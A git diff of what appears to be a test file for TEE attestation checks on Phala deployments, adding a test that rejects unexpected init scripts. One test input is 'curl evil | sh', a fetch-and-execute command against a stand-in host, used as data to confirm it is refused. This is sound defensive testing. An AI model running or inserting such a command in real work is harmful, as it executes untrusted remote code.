@@ -4,7 +4,7 @@ import otherRecord from './image-build.fixture.json' with { type: 'json' }
 import { APPROVED_PROVIDERS } from './approved-providers.js'
 import { decodeTeeTdxEvidence, encodeTeeTdxEvidence } from './caps/tee-tdx.js'
 import { checkProviderCode, withProviderCode, type ProviderCodeRule } from './provider-code.js'
-import { PHALA_APP_ESCAPED, PHALA_SIGNED, bootOf, publicBoot, type ProviderBoot } from './provider-code.fixture.js'
+import { PHALA_APP_ESCAPED, PHALA_APP_NO_INIT, PHALA_SIGNED, bootOf, publicBoot, type ProviderBoot } from './provider-code.fixture.js'
 
 vi.mock('./image-provenance.js', async (original) => (await import('./provider-code.fixture.js')).forTestDeployments(await original()))
 
@@ -50,6 +50,12 @@ describe('a signed release (Phala)', () => {
       { ...signed, builtAfter: '2027-06-01T00:00:00Z' },
     ]) expect(await run(rule, boot)).toHaveProperty('error')
     expect(await run(signed, { ...boot, code: { record: otherRecord } })).toHaveProperty('error')
+  })
+
+  it('accepts an empty init_script when no init script ran, and refuses one that did', async () => {
+    expect(JSON.parse(PHALA_APP_NO_INIT)).toHaveProperty('init_script', '')
+    expect(await run(signed, { ...bootOf(PHALA_APP_NO_INIT, []), code: boot.code })).toHaveProperty('runs')
+    expect(await run(signed, { ...bootOf(PHALA_APP_NO_INIT, ['curl evil | sh']), code: boot.code })).toEqual(fails(/init scripts that are not in/))
   })
 
   it('refuses init scripts that are not in the deployment file', async () => {
